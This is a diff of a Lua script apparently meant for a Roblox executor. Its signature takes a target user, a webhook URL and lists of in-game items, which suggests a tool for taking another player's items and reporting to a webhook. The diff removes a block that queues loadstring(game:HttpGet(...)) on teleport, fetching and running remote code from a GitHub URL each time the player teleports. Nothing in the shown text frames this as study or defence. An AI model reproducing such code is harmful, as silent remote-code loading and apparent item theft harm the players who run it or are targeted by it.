@@ -1,3 +1,7 @@
+-- language: Lua, file: chocola.lua, runtime: Roblox executor
+
+getgenv().CHOCOLA_ARGS = getgenv().CHOCOLA_ARGS or {}
+
 return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
 	repeat task.wait() until game:IsLoaded()
 
@@ -1038,13 +1042,4 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 			end
 		end)
 	end)
-end
-
-do
-	local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"
-
-	local queueTeleport = queue_on_teleport or queueonteleport or queueteleport
-	if queueTeleport then
-		queueTeleport(('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL))
-	end
 end
